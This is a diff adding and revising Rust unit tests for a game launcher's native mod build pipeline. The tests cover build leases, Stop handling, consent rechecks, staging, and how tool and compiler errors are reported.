+        let offline = || sdk_cache::Refusal::Offline {
+            build: "the Nov 13 update".into(),
+            bytes: None,
+        };
+        arm_cancel();
+        assert_ne!(refused_unless_stopped(offline()), CANCELLED);
+        cancel();
+        let stopped = refused_unless_stopped(offline());
+        arm_cancel();
+        assert_eq!(stopped, CANCELLED);
+    }
+
+    /// #18669: native mods turned off in Storage while a build waits for the last cleanup stop
+    /// that build once it takes its turn, before any build step.
+    #[test]
+    fn a_waiting_build_checks_consent_again_once_it_takes_its_turn() {
+        let _guard = scratch_state();
+        let original = backend::Settings::load();
+        backend::Settings::load().allow_native_mods().unwrap();
+        let (release, released) = std::sync::mpsc::channel::<()>();
+        let (held, holding) = std::sync::mpsc::channel();
+        // The last build's cleanup, holding the turn until it is told to end.
+        let cleanup = std::thread::spawn(move || {
+            let _turn = BUILD_TURN
+                .lock()
+                .unwrap_or_else(std::sync::PoisonError::into_inner);
+            held.send(()).unwrap();
+            let _ = released.recv();
+        });
+        holding.recv().unwrap();
+        let steps = std::cell::RefCell::new(Vec::new());
+        let result = build_then(
+            "v0.0.0-not-installed",
+            || -> Result<PathBuf, String> { panic!("staged without consent") },
+            false,
+            &instances::selected(),
+            None,
+            Asked {
+                caller: Caller::Window,
+                back_up: false,
+            },
+            |step| {
+                if matches!(step, Step::Waiting) {
+                    let mut settings = backend::Settings::load();
+                    settings.native_mods_allowed_at = None;
+                    settings.save().unwrap();
+                    release.send(()).unwrap();
+                }
+                steps.borrow_mut().push(step.label());
+            },
+            |_| false,
+            |result| result,
+        );
+        cleanup.join().unwrap();
+        original.save().unwrap();
+        assert!(
+            matches!(result, Err(Failed::NoConsent)),
+            "{:?}",
+            result.map_err(String::from)
+        );
+        assert_eq!(*steps.borrow(), [Step::Waiting.label()]);
+    }
+
+    /// #18669 with #18659: a window build that waited for its base's Prepare then waits for the
+    /// last build's cleanup, and builds the instance and base its request captured.
+    #[test]
+    fn a_build_that_waited_for_prepare_waits_for_the_cleanup_then_builds_what_it_captured() {
+        use prepare_first::{Next, Now, Snapshot, Waiting};
+        let _guard = scratch_state();
+        let original = backend::Settings::load();
+        backend::Settings::load().allow_native_mods().unwrap();
+        let instance = instances::selected();
+        let base = "v0.0.0-captured-base";
+        let waiting = Waiting {
+            snapshot: Snapshot::of(&instance, None, base.into(), false, true),
+            needs: base.into(),
+            started: true,
+        };
+        let now = |preparing, ended| Now {
+            snapshot: Some(waiting.snapshot.clone()),
+            preparing,
+            installing: None,
+            ended,
+        };
+        let unprepared = |tag: &str| Err(backend::NotReady::Unprepared(tag.into()));
         assert_eq!(
-            classify(false, Some(&now), &now),
-            Plan::Incremental(vec!["the build settings".into()])
+            prepare_first::next(&waiting, &now(true, None), unprepared),
+            Next::Wait
+        );
+        assert_eq!(
+            prepare_first::next(&waiting, &now(false, Some((base, None))), |_| Ok(())),
+            Next::Build
+        );
+        // Prepare ended, but the last build still cleans up: the worker waits for its turn.
+        let (release, released) = std::sync::mpsc::channel::<()>();
+        let (held, holding) = std::sync::mpsc::channel();
+        let cleanup = std::thread::spawn(move || {
+            let _turn = BUILD_TURN
+                .lock()
+                .unwrap_or_else(std::sync::PoisonError::into_inner);
+            held.send(()).unwrap();
+            let _ = released.recv();
+        });
+        holding.recv().unwrap();
+        let folder = dir("waited-for-prepare");
+        write_bundle(&folder, "hello", "fn hook() {}");
+        let steps = std::cell::RefCell::new(Vec::new());
+        let result = build_then(
+            &waiting.snapshot.base,
+            // The shared staging folder is written only once this build has its turn.
+            || {
+                steps.borrow_mut().push("staged".to_string());
+                Ok(folder.clone())
+            },
+            false,
+            &instance,
+            None,
+            Asked {
+                caller: Caller::Window,
+                back_up: waiting.snapshot.back_up,
+            },
+            |step| {
+                if matches!(step, Step::Waiting) {
+                    release.send(()).unwrap();
+                }
+                steps.borrow_mut().push(step.label());
+            },
+            |_| false,
+            |result| result,
+        );
+        cleanup.join().unwrap();
+        original.save().unwrap();
+        assert_eq!(
+            steps.borrow().get(..2),
+            Some(&[Step::Waiting.label(), "staged".to_string()][..])
+        );
+        // It went on to build the captured base, which isn't installed here: the build names it.
+        let error = String::from(result.unwrap_err());
+        assert!(error.contains(base), "{error}");
+    }
+
+    /// #19294: the Mods tab's route check needs no build lease, so one running beside a build
+    /// can't make that build wait or fail.
+    #[test]
+    fn a_route_check_runs_beside_a_build_without_its_lease() {
+        let _guard = scratch_state();
+        let original = backend::Settings::load();
+        backend::Settings::load().allow_native_mods().unwrap();
+        let home = dir("routes-beside-build");
+        let build = crate::native_cache::Cache::acquire(&backend::build_dir()).unwrap();
+        let checked = routes(&home, None).map_err(String::from);
+        drop(build);
+        original.save().unwrap();
+        let _ = fs::remove_dir_all(home);
+        // It read the instance's mods, which a check refused for the build's lease never does.
+        let error = checked.unwrap_err();
+        assert_ne!(error, cache_error(crate::native_cache::Error::Busy));
+        assert!(error.contains("No native mod is turned on"), "{error}");
+    }
+
+    /// #19294: a build started while a cache cleanup, Settings → Storage or another launcher's
+    /// build holds the build lease says it waits, and builds once the lease is let go.
+    #[test]
+    fn a_build_waits_for_a_held_lease_then_builds() {
+        let _guard = scratch_state();
+        let original = backend::Settings::load();
+        backend::Settings::load().allow_native_mods().unwrap();
+        let (release, released) = std::sync::mpsc::channel::<()>();
+        let (held, holding) = std::sync::mpsc::channel();
+        let cleanup = std::thread::spawn(move || {
+            let _lease = crate::native_cache::Cache::acquire(&backend::build_dir()).unwrap();
+            held.send(()).unwrap();
+            // Bounded: a build that never waits must fail this test, not hang it.
+            let _ = released.recv_timeout(std::time::Duration::from_secs(30));
+        });
+        holding.recv().unwrap();
+        let steps = std::cell::RefCell::new(Vec::new());
+        let result = build_then(
+            "v0.0.0-not-installed",
+            // Runs only once the build has the lease.
+            || -> Result<PathBuf, String> {
+                steps.borrow_mut().push("staged".to_string());
+                Err("staged".into())
+            },
+            false,
+            &instances::selected(),
+            None,
+            Asked {
+                caller: Caller::Window,
+                back_up: false,
+            },
+            |step| {
+                if matches!(step, Step::Busy) {
+                    release.send(()).unwrap();
+                }
+                steps.borrow_mut().push(step.label());
+            },
+            |_| false,
+            |result| result,
+        );
+        cleanup.join().unwrap();
+        original.save().unwrap();
+        assert!(
+            matches!(&result, Err(Failed::Other(error)) if error == "staged"),
+            "{:?}",
+            result.map_err(String::from)
+        );
+        assert_eq!(*steps.borrow(), [Step::Busy.label(), "staged".to_string()]);
+    }
+
+    /// #19294: Stop ends a build's wait for a held build lease, and nothing of the build runs.
+    #[test]
+    fn stop_ends_a_builds_wait_for_a_held_lease() {
+        let _guard = scratch_state();
+        let original = backend::Settings::load();
+        backend::Settings::load().allow_native_mods().unwrap();
+        let held = crate::native_cache::Cache::acquire(&backend::build_dir()).unwrap();
+        let steps = std::cell::RefCell::new(Vec::new());
+        let result = build_then(
+            "v0.0.0-not-installed",
+            || -> Result<PathBuf, String> { panic!("staged while the lease was held") },
+            false,
+            &instances::selected(),
+            None,
+            Asked {
+                caller: Caller::Window,
+                back_up: false,
+            },
+            |step| {
+                if matches!(step, Step::Busy) {
+                    cancel();
+                }
+                steps.borrow_mut().push(step.label());
+            },
+            |_| false,
+            |result| result,
+        );
+        drop(held);
+        CANCEL.store(false, Ordering::Relaxed);
+        original.save().unwrap();
+        assert!(
+            matches!(&result, Err(Failed::Other(error)) if error == CANCELLED),
+            "{:?}",
+            result.map_err(String::from)
+        );
+        assert_eq!(*steps.borrow(), [Step::Busy.label()]);
+    }
+
+    /// #19294: the command line's build of an instance's installed mods, queued behind a held
+    /// lease, stages them only once it has the lease: the shared staging folder the holder builds
+    /// from stays as it is while this one waits.
+    #[test]
+    fn a_queued_build_of_the_installed_mods_stages_them_only_once_it_has_the_lease() {
+        let _guard = scratch_state();
+        let original = backend::Settings::load();
+        backend::Settings::load().allow_native_mods().unwrap();
+        let incoming = installed_incoming();
+        fs::create_dir_all(&incoming).unwrap();
+        let sentinel = incoming.join("the-running-build-reads-this");
+        fs::write(&sentinel, b"kept").unwrap();
+        let held = crate::native_cache::Cache::acquire(&backend::build_dir()).unwrap();
+        let kept_while_waiting = std::cell::Cell::new(false);
+        let result = build_installed(
+            "v0.0.0-not-installed",
+            &instances::selected(),
+            None,
+            Asked {
+                caller: Caller::CommandLine,
+                back_up: false,
+            },
+            |step| {
+                if matches!(step, Step::Busy) {
+                    kept_while_waiting.set(sentinel.is_file());
+                    cancel();
+                }
+            },
+            |_| false,
+        );
+        drop(held);
+        CANCEL.store(false, Ordering::Relaxed);
+        original.save().unwrap();
+        let kept = fs::read(&sentinel);
+        let _ = fs::remove_dir_all(&incoming);
+        assert!(kept_while_waiting.get());
+        assert_eq!(kept.unwrap(), b"kept");
+        assert!(
+            matches!(&result, Err(Failed::Other(error)) if error == CANCELLED),
+            "{:?}",
+            result.map_err(String::from)
         );
     }
 
-    #[allow(non_snake_case)]
-    fn First_label() -> String {
-        Plan::First.label()
+    /// #19294: native mods turned off while a server export waits for a held lease end the
+    /// export once it has the lease, before anything is exported.
+    #[test]
+    fn a_server_export_checks_consent_again_once_it_has_the_lease() {
+        let _guard = scratch_state();
+        let original = backend::Settings::load();
+        backend::Settings::load().allow_native_mods().unwrap();
+        let (release, released) = std::sync::mpsc::channel::<()>();
+        let (held, holding) = std::sync::mpsc::channel();
+        let holder = std::thread::spawn(move || {
+            let _lease = crate::native_cache::Cache::acquire(&backend::build_dir()).unwrap();
+            held.send(()).unwrap();
+            let _ = released.recv_timeout(std::time::Duration::from_secs(30));
+        });
+        holding.recv().unwrap();
+        let scratch = dir("server-consent");
+        let output = scratch.join("server");
+        let result = build_server(
+            "v0.0.0-not-installed",
+            &scratch,
+            &output,
+            None,
+            false,
+            |step| {
+                if matches!(step, Step::Busy) {
+                    let mut settings = backend::Settings::load();
+                    settings.native_mods_allowed_at = None;
+                    settings.save().unwrap();
+                    release.send(()).unwrap();
+                }
+            },
+            |_| false,
+        );
+        holder.join().unwrap();
+        original.save().unwrap();
+        let exported = output.exists();
+        let _ = fs::remove_dir_all(scratch);
+        assert!(!exported);
+        let expected = String::from(Failed::NoConsent);
+        assert!(
+            matches!(&result, Err(Failed::Other(error)) if *error == expected),
+            "{:?}",
+            result.map_err(String::from)
+        );
     }
 
+    /// #19294: Stop pressed while a build waits, just before the holder lets the lease go, still
+    /// ends the build before it stages anything.
     #[test]
-    fn the_steps_name_the_profile_and_the_outcome() {
-        assert_eq!(
-            Step::Plan(Plan::UpToDate, Profile::Performance).label(),
-            "Up to date (no build needed) (performance)"
+    fn stop_as_the_lease_is_let_go_still_ends_the_build() {
+        let _guard = scratch_state();
+        let original = backend::Settings::load();
+        backend::Settings::load().allow_native_mods().unwrap();
+        let (waiting, waits) = std::sync::mpsc::channel::<()>();
+        let (held, holding) = std::sync::mpsc::channel();
+        let holder = std::thread::spawn(move || {
+            let lease = crate::native_cache::Cache::acquire(&backend::build_dir()).unwrap();
+            held.send(()).unwrap();
+            if waits
+                .recv_timeout(std::time::Duration::from_secs(30))
+                .is_ok()
+            {
+                // Inside the build's 100 ms pause between tries: Stop, then the lease goes.
+                std::thread::sleep(std::time::Duration::from_millis(30));
+                cancel();
+                drop(lease);
+            }
+        });
+        holding.recv().unwrap();
+        let result = build_then(
+            "v0.0.0-not-installed",
+            || -> Result<PathBuf, String> { panic!("staged after Stop") },
+            false,
+            &instances::selected(),
+            None,
+            Asked {
+                caller: Caller::Window,
+                back_up: false,
+            },
+            |step| {
+                if matches!(step, Step::Busy) {
+                    waiting.send(()).unwrap();
+                }
+            },
+            |_| false,
+            |result| result,
         );
-        let compile = Step::Compile {
-            done: 12,
-            total: Some(430),
-            name: "serde".into(),
-            profile: Profile::Performance,
+        holder.join().unwrap();
+        CANCEL.store(false, Ordering::Relaxed);
+        original.save().unwrap();
+        assert!(
+            matches!(&result, Err(Failed::Other(error)) if error == CANCELLED),
+            "{:?}",
+            result.map_err(String::from)
+        );
+    }
+
+    /// #18669: the command line's build of the installed mods whose lease can't be taken (not
+    /// busy) still warns of the old-format mods it leaves out, before the lease failure.
+    #[test]
+    fn a_failed_lease_still_warns_of_old_format_installed_mods() {
+        let _guard = scratch_state();
+        let original = backend::Settings::load();
+        backend::Settings::load().allow_native_mods().unwrap();
+        let home = dir("legacy-lease-home");
+        fs::create_dir_all(home.join(INSTALLED)).unwrap();
+        write_legacy_hmod(&home.join(INSTALLED).join("fps_counter.hmod"));
+        let instance = Instance {
+            home: home.clone(),
+            ..instances::selected()
         };
-        assert_eq!(
-            compile.label(),
-            "Compiling the game (performance): 12 of 430 crates, now serde"
+        // A folder where the lease file should be: the lease fails, not as busy.
+        struct Folder(PathBuf);
+        impl Drop for Folder {
+            fn drop(&mut self) {
+                let _ = fs::remove_dir_all(&self.0);
+            }
+        }
+        let lock = Folder(backend::build_dir().join("native/.build.lock"));
+        let _ = fs::remove_file(&lock.0);
+        fs::create_dir_all(&lock.0).unwrap();
+        let result = build(
+            "v0.0.0-not-installed",
+            &installed_incoming(),
+            &instance,
+            None,
+            Asked {
+                caller: Caller::CommandLine,
+                back_up: false,
+            },
+            |_| {},
+            |_| false,
         );
-        let done = |secs, profile, plan| Step::Done {
-            secs,
-            profile,
-            plan,
+        drop(lock);
+        original.save().unwrap();
+        let log = fs::read_to_string(log_path()).unwrap();
+        let error = String::from(result.unwrap_err());
+        assert_ne!(error, cache_error(crate::native_cache::Error::Busy));
+        let warned = log.find("fps_counter.hmod").expect(&log);
+        let failed = log.find("The build failed:").expect(&log);
+        assert!(warned < failed, "{log}");
+        let _ = fs::remove_dir_all(home);
+    }
+
+    /// #18669: a build that panics still gives the window a result, with the panic in the log;
+    /// one that panics after handing its result on gives no second one.
+    #[test]
+    fn a_panicking_build_still_delivers_one_result() {
+        let _guard = scratch_state();
+        clear_log().unwrap();
+        let got = std::cell::RefCell::new(Vec::new());
+        deliver_once::<String>(
+            |_| panic!("the build broke"),
+            |result| got.borrow_mut().push(result),
+        );
+        assert!(
+            matches!(got.borrow().as_slice(), [Err(Failed::Other(_))]),
+            "{:?}",
+            got.borrow().iter().map(|r| r.is_ok()).collect::<Vec<_>>()
+        );
+        let log = fs::read_to_string(log_path()).unwrap();
+        assert!(log.contains("Internal error: the build broke"), "{log}");
+
+        got.borrow_mut().clear();
+        deliver_once(
+            |deliver| {
+                deliver(Ok("built".to_string()));
+                panic!("the cleanup broke");
+            },
+            |result| got.borrow_mut().push(result),
+        );
+        assert!(
+            matches!(got.borrow().as_slice(), [Ok(version)] if version == "built"),
+            "{:?}",
+            got.borrow().iter().map(|r| r.is_ok()).collect::<Vec<_>>()
+        );
+    }
+
+    /// The build's result is written before the cache cleanup (#18469), so it is the build's
+    /// last line: only the cleanup's own notes (what it freed, what it kept) may follow it.
+    fn assert_result_then_cleanup(log: &str, result: &str) {
+        let lines: Vec<&str> = log.lines().collect();
+        let Some(at) = lines.iter().rposition(|l| *l == result) else {
+            panic!("no `{result}` line: {log}");
         };
-        assert_eq!(
-            done(42, Profile::Performance, Plan::Incremental(vec![])).label(),
-            "Built in 42 s (performance, incremental)"
-        );
-        assert_eq!(
-            done(125, Profile::Release, Plan::First).label(),
-            "Built in 2 min 5 s (release, first build)"
+        assert!(
+            lines[at + 1..]
+                .iter()
+                .all(|l| l.starts_with("warning: ") || l.starts_with("Freed ")),
+            "only cleanup notes may follow `{result}`: {log}"
         );
     }
 
@@ -3665,8 +6049,49 @@ mod tests {
         assert!(!to.join("gone.rs").exists());
     }
 
+    /// #10421: a Nightly's source carries its commit's time, older than a build made since on
+    /// another Nightly. Its changed files must reach the stage newer than that build, or Cargo
+    /// keeps the old crate.
+    #[test]
+    fn a_changed_file_is_newer_than_the_last_build_even_from_an_older_source() {
+        use std::time::{Duration, SystemTime};
+        let (from, to) = (dir("sync-old-from"), dir("sync-old-to"));
+        let commit = SystemTime::UNIX_EPOCH + Duration::from_secs(1_000_000_000);
+        fs::create_dir_all(from.join("crates/horizon-core/src")).unwrap();
+        let file = from.join("crates/horizon-core/src/storage.rs");
+        fs::write(&file, "pub fn unpack_into() {}").unwrap();
+        fs::File::options()
+            .write(true)
+            .open(&file)
+            .unwrap()
+            .set_modified(commit)
+            .unwrap();
+        fs::create_dir_all(to.join("crates/horizon-core/src")).unwrap();
+        fs::write(
+            to.join("crates/horizon-core/src/storage.rs"),
+            "pub fn unpack() {}",
+        )
+        .unwrap();
+        // The older Nightly's build: Cargo records when it started.
+        let built = SystemTime::now();
+        std::thread::sleep(Duration::from_millis(20));
+        sync(&from, &to).unwrap();
+        let staged = to.join("crates/horizon-core/src/storage.rs");
+        assert_eq!(
+            fs::read_to_string(&staged).unwrap(),
+            "pub fn unpack_into() {}"
+        );
+        assert!(fs::metadata(&staged).unwrap().modified().unwrap() > built);
+        // A file new to the stage too.
+        fs::remove_dir_all(&to).unwrap();
+        sync(&from, &to).unwrap();
+        assert!(fs::metadata(&staged).unwrap().modified().unwrap() > built);
+        fs::remove_dir_all(from).unwrap();
+        fs::remove_dir_all(to).unwrap();
+    }
+
     /// levzzz5154's decision (2026-10-29): a rebuild stays on the Horizon the instance plays;
-    /// only "Rebuild on Horizon {version}" moves it to a newer one.
+    /// only an update (`--update`, `base_for`'s `update`) moves it to a newer one.
     #[test]
     fn a_rebuild_stays_on_the_instances_horizon_until_an_update() {
         let installed: Vec<String> = [
@@ -3701,135 +6126,93 @@ mod tests {
     }
 
     #[test]
-    fn the_newest_builds_no_instance_plays_are_kept() {
-        let at = |s: u64| std::time::UNIX_EPOCH + std::time::Duration::from_secs(s);
-        let builds: Vec<(String, std::time::SystemTime)> = [
-            ("native-a", 1),
-            ("native-b", 6),
-            ("native-c", 3),
-            ("native-d", 5),
-            ("native-e", 4),
-            ("native-f", 2),
-            ("native-g", 7),
-        ]
-        .map(|(v, s)| (v.to_string(), at(s)))
-        .to_vec();
-        // g was just built, b another instance plays: d, e and c are the newest spare ones.
-        let mut gone = stale(builds.clone(), "native-g", &["native-b".into()]);
-        gone.sort();
-        assert_eq!(gone, ["native-a", "native-f"]);
-        assert!(stale(builds[..4].to_vec(), "native-a", &[]).is_empty());
-    }
-
-    #[test]
-    fn the_game_compiles_outside_the_players_cargo_configuration() {
-        let rust = Toolchain {
-            dir: PathBuf::from("/rust/1.99.1-x"),
-        };
-        let stage = dir("stage-config");
-        let cmd = compile(
-            &rust,
-            &stage,
-            Target::Client,
-            Path::new("/native/target"),
-            Profile::Performance,
-            "horizon-client",
-        );
-        let args: Vec<String> = cmd
-            .get_args()
-            .map(|a| a.to_string_lossy().into_owned())
-            .collect();
-        assert_eq!(
-            args[..3],
-            [
-                "build",
-                "--manifest-path",
-                &*stage.join("Cargo.toml").to_string_lossy()
-            ]
-        );
-        assert!(
-            args.ends_with(&["-p", "horizon-client", "--bin", "horizon-client"].map(String::from))
-        );
-        let dir = cmd.get_current_dir().expect("a folder of its own");
-        assert!(
-            dir.has_root() && dir.parent().is_none(),
-            "{}",
-            dir.display()
-        );
-        // The workspace's own configuration still applies.
-        fs::create_dir_all(stage.join(".cargo")).unwrap();
-        fs::write(stage.join(".cargo/config.toml"), "").unwrap();
-        let cmd = compile(
-            &rust,
-            &stage,
-            Target::Client,
-            Path::new("/native/target"),
-            Profile::Performance,
-            "horizon-client",
-        );
-        let args: Vec<_> = cmd.get_args().collect();
-        assert_eq!(args[1], "--config");
-        assert_eq!(args[2], stage.join(".cargo/config.toml"));
-    }
-
-    #[test]
-    fn builds_fall_back_to_release_where_the_source_has_no_fast_profile() {
-        let d = dir("profile");
-        assert_eq!(profile_of(&d, Profile::Performance), Profile::Release);
-        fs::write(d.join("Cargo.toml"), "[profile.release]\nlto = \"thin\"\n").unwrap();
-        assert_eq!(profile_of(&d, Profile::Performance), Profile::Release);
-        fs::write(
-            d.join("Cargo.toml"),
-            "[profile.release]\nlto = \"thin\"\n[profile.fast]\ninherits = \"release\"\n",
-        )
-        .unwrap();
-        assert_eq!(profile_of(&d, Profile::Performance), Profile::Performance);
-        assert_eq!(
-            profile_of(&d, Profile::Release),
-            Profile::Release,
-            "the player's choice of release stays"
-        );
-        let rust = Toolchain {
-            dir: PathBuf::from("/rust/1.99.1-x"),
-        };
-        let args = |profile| -> Vec<String> {
-            compile(
-                &rust,
-                &d,
-                Target::Client,
-                Path::new("/native/target"),
-                profile,
-                "horizon-client",
-            )
-            .get_args()
-            .map(|a| a.to_string_lossy().into_owned())
-            .collect()
-        };
-        let performance = args(Profile::Performance);
-        assert!(performance.windows(2).any(|w| w == ["--profile", "fast"]));
-        assert!(!performance.contains(&"--config".to_string()));
-        let dev = args(Profile::Dev);
-        assert!(dev.windows(2).any(|w| w == ["--profile", "fast"]));
-        assert!(dev.windows(2).any(|w| w
-            == [
-                "--config",
-                "profile.fast.package.horizon-client.opt-level=0"
-            ]));
-        let release = args(Profile::Release);
-        assert!(release.windows(2).any(|w| w == ["--profile", "release"]));
-        assert!(
-            !release.contains(&"--config".to_string()),
-            "the release's own stays"
-        );
-    }
-
-    #[test]
     fn tool_errors_read_in_one_line() {
         let err = "{\n  \"code\": \"E_REVISION\",\n  \"message\": \"requires exact Horizon revision a\",\n  \"file\": \"m.toml\"\n}";
         assert_eq!(
             diagnostic(err).as_deref(),
             Some("E_REVISION: requires exact Horizon revision a (m.toml)")
         );
+    }
+
+    #[test]
+    fn a_tool_error_starts_with_the_mod_that_does_not_apply() {
+        // horizon-mixins e8cd0aa on Horizon 998b1d8 with fast_items 0.1.0 and appleskin 1.0.0
+        // (made for ba6344a), as a player's build was on 2026-11-04.
+        let err = r#"{
+  "code": "E_TARGET_NOT_FOUND",
+  "message": "no source function 'horizon_client::game::titles::Game<'_>::draw_titles'",
+  "file": "/home/p/.local/share/horizon-launcher/native/mixins.incoming/appleskin/horizon-mixin.toml",
+  "mod_id": "appleskin",
+  "injection_id": "hud",
+  "target": "horizon_client::game::titles::Game<'_>::draw_titles"
+}"#;
+        let line = diagnostic(err).unwrap();
+        assert!(
+            line.starts_with("appleskin (hud): E_TARGET_NOT_FOUND: no source function"),
+            "{line}"
+        );
+        // About a whole mod, no injection in it.
+        let err = r#"{"code": "E_REVISION", "message": "pinned to a", "mod_id": "chop"}"#;
+        assert_eq!(
+            diagnostic(err).as_deref(),
+            Some("chop: E_REVISION: pinned to a")
+        );
+    }
+
+    #[test]
+    fn a_tool_error_without_mod_id_extracts_culprit_from_file_path() {
+        // horizon-mixins e8cd0aa emits E_MODULE_CONFLICT without mod_id (issue #9391).
+        let err = r#"{
+  "code": "E_MODULE_CONFLICT",
+  "message": "conflict in module horizon_physics",
+  "file": "/home/p/.local/share/horizon-launcher/native/mixins.incoming/horizon_physics/horizon-mixin.toml"
+}"#;
+        let line = diagnostic(err).unwrap();
+        assert!(
+            line.starts_with(
+                "horizon_physics: E_MODULE_CONFLICT: conflict in module horizon_physics"
+            ),
+            "{line}"
+        );
+
+        // Windows path with backslashes
+        let err_win = r#"{
+  "code": "E_MODULE_CONFLICT",
+  "message": "conflict in module biomecompass",
+  "file": "C:\\Users\\p\\AppData\\Local\\horizon-launcher\\native\\mixins.incoming\\biomecompass\\horizon-mixin.toml"
+}"#;
+        let line_win = diagnostic(err_win).unwrap();
+        assert!(
+            line_win
+                .starts_with("biomecompass: E_MODULE_CONFLICT: conflict in module biomecompass"),
+            "{line_win}"
+        );
+
+        // mods.incoming path
+        let err_mods = r#"{
+  "code": "E_MODULE_CONFLICT",
+  "message": "conflict in module worldedit",
+  "file": "/home/p/.local/share/horizon-launcher/native/mods.incoming/worldedit/horizon-mod.toml"
+}"#;
+        let line_mods = diagnostic(err_mods).unwrap();
+        assert!(
+            line_mods.starts_with("worldedit: E_MODULE_CONFLICT: conflict in module worldedit"),
+            "{line_mods}"
+        );
+    }
+
+    #[test]
+    fn a_mods_own_compile_failure_is_traced_to_that_mod() {
+        let ids = ["greeter".to_owned(), "fast-ore".to_owned()];
+        let error = failure(
+            &compiling_mod("fast-ore"),
+            "exit status: 101",
+            &["error[E0425]: cannot find value `speed`".into()],
+            &[],
+        );
+        assert_eq!(compile_failed_mod(&error, &ids), Some(&ids[1]));
+        let game = failure("Compiling the game", "exit status: 101", &[], &[]);
+        assert_eq!(compile_failed_mod(&game, &ids), None);
     }
 
     #[test]
@@ -3854,4 +6237,100 @@ mod tests {
         let e = failure("horizon-mixins", "exit status: 1", &errors, &errors);
         assert!(e.contains("The end of its output") && e.matches("alsa-sys").count() == 1);
     }
+
+    /// Smart App Control refusing a build script (#5911): cargo names the crate, Windows' reason
+    /// is only in a `Caused by` line in the middle of its output, so the error leads with what to do.
+    #[cfg(unix)]
+    #[test]
+    fn a_build_smart_app_control_blocked_says_how_to_build() {
+        let _guard = scratch_state();
+        clear_log().unwrap();
+        // cargo's output on Windows 11 25H2 with Smart App Control on (the report in #5911).
+        let mut cmd = Command::new("sh");
+        cmd.args(["-c", r#"
+            echo 'error: failed to run custom build command for `quote v1.0.47`' >&2
+            echo 'Caused by:' >&2
+            echo '  could not execute process `C:\target\build-script-build` (never executed)' >&2
+            echo 'Caused by:' >&2
+            echo '  An Application Control policy has blocked this file. (os error 4551)' >&2
+            for i in 1 2 3 4 5 6 7 8 9 10 11 12 13; do echo "warning: build failed, waiting ($i)" >&2; done
+            exit 101
+        "#]);
+        let e = run(cmd, "Building horizon-mixins", |_| {}).unwrap_err();
+        assert!(e.starts_with(&rust_toolchain::smart_app_control()), "{e}");
+        assert!(e.contains("quote v1.0.47"), "{e}");
+        // Another failure says nothing about it.
+        let mut cmd = Command::new("sh");
+        cmd.args([
+            "-c",
+            "echo 'error: could not compile `horizon-client`' >&2; exit 101",
+        ]);
+        let e = run(cmd, "Compiling the game", |_| {}).unwrap_err();
+        assert!(!e.contains("Smart App Control"), "{e}");
+    }
+
+    /// A command that succeeds leaves its time in the build log; one that fails leaves none.
+    #[cfg(unix)]
+    #[test]
+    #[ignore = "daily"]
+    fn each_command_logs_its_time() {
+        let _guard = scratch_state();
+        clear_log().unwrap();
+        // Its stdout, which goes to the log, does not end its line.
+        let mut cmd = Command::new("sh");
+        cmd.args(["-c", "printf output; sleep 0.05"]);
+        run(cmd, "Linking the game", |_| {}).unwrap();
+        let mut cmd = Command::new("sh");
+        cmd.args(["-c", "exit 1"]);
+        run(cmd, "Compiling fnr_alpha", |_| {}).unwrap_err();
+        let log = fs::read_to_string(log_path()).unwrap();
+        let ms: u64 = log
+            .lines()
+            .find_map(|line| line.strip_prefix("Linking the game: ")?.strip_suffix(" ms"))
+            .unwrap_or_else(|| panic!("no timing line in {log}"))
+            .parse()
+            .unwrap();
+        assert!(ms >= 50, "{log}");
+        assert!(log.lines().any(|line| line == "output"), "{log}");
+        assert!(!log.contains("Compiling fnr_alpha: "), "{log}");
+    }
 }
+
+#[cfg(test)]
+mod registry_binary_tests {
+    #[test]
+    fn source_preparation_lookup_requires_exact_build_and_target() {
+        let index = horizon_platform::mod_package::index::Index::parse(include_str!(
+            "../../crates/horizon-mod-package/tests/index/index-v1.json"
+        ))
+        .unwrap();
+        let mut version = index.project("coords_hud").unwrap().versions[0].clone();
+        version.native_binaries = vec![horizon_platform::mod_package::index::NativeBinary {
+            build: "exact-build".into(),
+            target: "aarch64-apple-darwin".into(),
+            file: version.file.clone(),
+        }];
+        assert_eq!(
+            version
+                .native_binary("exact-build", "aarch64-apple-darwin")
+                .unwrap()
+                .file
+                .name,
+            "coords_hud-0.1.0.hmod"
+        );
+        assert!(version
+            .native_binary("other-build", "aarch64-apple-darwin")
+            .is_err());
+        assert!(version
+            .native_binary("exact-build", "x86_64-apple-darwin")
+            .is_err());
+        version.native_binaries.clear();
+        assert!(version
+            .native_binary("exact-build", "aarch64-apple-darwin")
+            .is_err());
+    }
+}
+
+#[cfg(all(test, unix))]
+#[path = "native_mods/tests/runtime_leases.rs"]
+mod runtime_leases_tests;
